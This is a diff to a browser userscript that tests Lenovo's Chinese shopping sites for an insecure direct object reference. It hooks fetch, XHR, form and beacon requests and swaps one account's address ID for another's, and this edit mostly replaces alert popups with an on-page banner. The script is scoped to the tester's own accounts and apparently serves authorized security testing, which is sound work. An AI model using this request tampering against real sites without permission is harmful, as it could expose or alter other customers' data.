@@ -1,7 +1,7 @@
 // ==UserScript==
 // @name         Lenovo IDOR test (own A/B accounts only)
 // @namespace    muse-src-digging
-// @version      1.6
+// @version      1.7
 // @description  One-shot: swap own address ID value (any field name) in fetch/XHR/form/beacon to second own account's test address. Logs address-like requests. Disable after test.
 // @match        https://mbuy.lenovo.com.cn/*
 // @match        https://buy.lenovo.com.cn/*
@@ -12,11 +12,11 @@
 // ==/UserScript==
 (function () {
   'use strict';
-  document.addEventListener('DOMContentLoaded',function(){var d=document.createElement('div');d.textContent='lenovo-idor-running';d.style.cssText='position:fixed;top:0;left:0;z-index:99999;background:red;color:#fff;padding:8px';document.body.appendChild(d);});
+  document.addEventListener('DOMContentLoaded',function(){var d=document.createElement('div');d.id='lenovo-idor-banner';d.textContent='lenovo-idor-running';d.style.cssText='position:fixed;top:0;left:0;z-index:99999;background:red;color:#fff;padding:8px';document.body.appendChild(d);});
   var OWN_ID = '12485826';    // first own account's test address
   var TARGET_ID = '12485806'; // second own account's test address
   var swapped = false;
-  var alertedNoId = false;
+  var alertedNoId=false;function show(m){try{var b=document.getElementById('lenovo-idor-banner');if(b)b.textContent=m;localStorage.setItem('lenovo-idor-last',m);}catch(e){}}
   var w = (typeof unsafeWindow !== 'undefined') ? unsafeWindow : (typeof window !== 'undefined' ? window : globalThis);
 
   function note(msg) {
@@ -90,7 +90,7 @@
     if (u.changed || b.changed) {
       swapped = true;
       note(kind + ' swapped ' + OWN_ID + ' -> ' + TARGET_ID + ' url=' + String(url).split('?')[0] + ' keys=' + bodyKeys(body));
-      try { w.alert('swapped'); } catch (e) {}
+      try { show('SWAPPED'); } catch (e) {}
       return b.body;
     }
     var bodyStr = typeof body === 'string' ? body : '';
@@ -98,7 +98,7 @@
       alertedNoId = true;
       var info = kind + ' address-like, no own ID. path=' + String(url).split('?')[0] + ' keys=' + bodyKeys(body);
       note(info);
-      try { w.alert('no-own-id: ' + info); } catch (e) {}
+      try { show('NO-OWN-ID'); } catch (e) {}
     } else if (isAddressLike(url, bodyStr)) {
       note(kind + ' saw ' + String(url).split('?')[0] + ' keys=' + bodyKeys(body));
     }
@@ -167,12 +167,12 @@
         hit.value = TARGET_ID;
         swapped = true;
         note(kind + ' swapped input name=' + (hit.name || hit.id) + ' action=' + (form.action || '') + ' fields=' + names.join(','));
-        try { w.alert('swapped'); } catch (e) {}
+        try { show('SWAPPED'); } catch (e) {}
       } else if (isAddressLike(form.action, names.join(',')) && !alertedNoId) {
         alertedNoId = true;
         var info = kind + ' form, no own ID. action=' + (form.action || '') + ' fields=' + names.join(',');
         note(info);
-        try { w.alert('no-own-id: ' + info); } catch (e) {}
+        try { show('NO-OWN-ID'); } catch (e) {}
       }
     } catch (e) { note('form hook error: ' + e); }
   }
@@ -190,7 +190,7 @@
     }
   } catch (e) {}
 
-  alert('lenovo-idor armed');/*armed-alert*/note('armed v1.3, own ' + OWN_ID + ' -> target ' + TARGET_ID + ', one-shot');
+  show('ARMED');/*armed-alert*/note('armed v1.3, own ' + OWN_ID + ' -> target ' + TARGET_ID + ', one-shot');
 
   // For local unit tests only; harmless in Tampermonkey.
   if (typeof module !== 'undefined' && module.exports) {
